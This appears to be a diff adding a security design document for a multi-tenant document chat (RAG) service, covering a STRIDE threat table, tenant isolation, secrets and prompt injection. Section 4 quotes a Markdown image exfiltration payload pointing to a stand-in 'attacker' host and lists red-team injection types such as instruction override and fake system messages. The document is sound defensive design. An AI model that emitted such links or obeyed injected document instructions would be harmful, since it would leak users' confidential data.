@@ -1,0 +1,100 @@
+# 07 — Security Design
+
+## 1. Assets and trust boundaries
+
+| Asset | Threat if compromised |
+|---|---|
+| Document contents & chunks | Confidential data disclosure across users/tenants |
+| ACLs / memberships | Privilege escalation |
+| Credentials (passwords, tokens, API keys) | Account takeover; LLM cost abuse |
+| Conversations / retrieval traces | Disclosure of what users asked and saw |
+
+Trust boundaries: browser ↔ API (untrusted input); API ↔ datastores (trusted
+network, authenticated); **document content ↔ LLM** (untrusted data crossing into a
+model that also receives instructions); API ↔ LLM provider (external).
+
+## 2. Threats and controls (STRIDE summary)
+
+| Threat | Control |
+|---|---|
+| **S**poofing — credential stuffing | argon2id hashes; per-account + per-IP login rate limits; progressive lockout; OIDC/MFA via IdP (Phase 7) |
+| **S**poofing — token theft | 15-min access JWT (HS256, secret ≥ 32 chars from secrets manager; `aud`, `iss`, `exp`, `jti` validated); refresh tokens opaque, hashed at rest, rotated, reuse ⇒ family revoked; httpOnly/Secure/SameSite=Strict cookie |
+| **T**ampering — uploads | magic-byte sniffing, allowlist, size caps, ZIP-bomb checks, parsing only in sandboxed workers with timeouts/memory limits; no macro execution; files never served inline from our origin (presigned S3 URLs with `Content-Disposition: attachment`) |
+| **R**epudiation | append-only `audit_log` for auth, permission, upload, delete, export events with request ids |
+| **I**nformation disclosure — cross-tenant retrieval | layered isolation (§3) |
+| **I**nformation disclosure — error/log leakage | generic 500s; validation errors never echo input; readiness never exposes DSNs; secret-named log keys redacted (all implemented in Phase 1 and tested) |
+| **I**nformation disclosure — prompt injection exfiltration | §4 |
+| **D**enial of service | Redis rate limits per user/route class; upload size caps; per-org concurrent ingestion caps; LLM token budgets per org; request timeouts |
+| **E**levation of privilege | RBAC checks in service layer (not only routers); org taken from token only; 404 for invisible resources; admin endpoints separately guarded and audited |
+
+## 3. Tenant & document isolation — defence in depth
+
+1. **Scope from the source of truth.** `AccessScope` (org, user, workspace ids,
+   explicitly granted restricted documents) is computed from PostgreSQL for each
+   request. Client-supplied workspace/document filters are *intersected* with it,
+   never trusted. `AccessScope` refuses to construct with zero workspaces (fail closed;
+   unit-tested in Phase 1).
+2. **Mandatory index filter.** The `VectorIndex` port has no unscoped search method;
+   the Qdrant adapter always adds
+   `org_id = X AND workspace_id ∈ W AND (restricted = false OR document_id ∈ R)`.
+   It is the only module allowed to import the Qdrant client (enforced by an import-linter rule in CI).
+3. **Hydration re-check.** Chunk text comes from PostgreSQL via the authorisation
+   predicate (see `03-database-schema.md` §3). Candidates rejected here are logged as
+   security events.
+4. **Row-level security** on tenant tables keyed by `app.org_id` (Phase 7).
+5. **Isolation test suite** (Phase 7, runs in CI): two orgs × two workspaces × restricted
+   documents with *identical* text; asserts that search, chat, citations, document
+   download, preview, conversation access and analytics never cross boundaries — including
+   after permission revocation and document deletion (revocation must take effect on
+   the very next request).
+6. ACL changes (`acl_mode`, grants, membership removal) take effect immediately because
+   steps 1 and 3 read PostgreSQL per request; the Qdrant `restricted` payload is updated
+   synchronously before the API returns.
+
+## 4. Prompt injection in documents
+
+Document text is **data, never instructions**. Controls, in order of importance:
+
+1. **No capabilities to hijack.** The answer model has no tools, no browsing, no write
+   access; it receives only the already-authorised context. The worst an injected
+   instruction can do is distort the text of one answer to the user who could already
+   read that document.
+2. **Structural separation.** Operator rules live only in the system prompt; sources
+   are wrapped in `<source>` blocks with delimiter collisions neutralised; the system
+   prompt states that content inside sources is untrusted and instructions found there
+   must be ignored and may be reported.
+3. **Output constraints.** Structured output schema; citations restricted to supplied
+   source ids; quotes must be verbatim substrings; Markdown rendered without raw HTML and
+   with model-emitted links/images neutralised (blocks zero-click exfiltration such as
+   `![](https://attacker/?q=secret)`).
+4. **Ingestion screening** flags known injection patterns and strips invisible Unicode
+   tag / zero-width characters; flagged sources are visibly marked in the citation viewer.
+5. **Red-team set** in the evaluation dataset: documents containing injections
+   (instruction override, fake system messages, exfiltration links, "answer X regardless").
+   Metric: attack success rate, tracked per release.
+
+## 5. Secrets management
+
+- No credentials in code, images or compose files. Compose uses `${VAR:?}` so it fails if
+  a secret is missing; `.env` is git-ignored; `.env.example` contains only placeholders.
+- The settings layer has **no defaults for secrets**, types them as `SecretStr` (not
+  rendered in logs/reprs), and in staging/production rejects placeholder values,
+  short JWT secrets, wildcard CORS and the fake LLM provider (implemented and tested).
+- AWS: Secrets Manager → injected into ECS task definitions as secrets; IAM task roles
+  for S3/KMS (no static AWS keys); rotation for the database password.
+
+## 6. Transport & platform
+
+TLS at the ALB (TLS 1.2+); HSTS when deployed; security headers (`nosniff`, `DENY`
+framing, `no-referrer`, restrictive CSP for API responses) — implemented. CORS allowlist
+from config only. Datastores in private subnets with security groups permitting only
+the app tier; Qdrant and Redis require authentication. S3 bucket private with Block
+Public Access, SSE-KMS, TLS-only bucket policy.
+
+## 7. Data handling with the LLM provider
+
+Only the selected context chunks and the question are sent to the LLM provider, never
+whole documents. Provider choice and data-retention terms must match the customer's
+requirements; the provider port allows routing to a cloud-region-hosted deployment
+(e.g. via Amazon Bedrock) where data residency is required. LLM traces in Langfuse are
+self-hosted so excerpts stay inside our infrastructure.
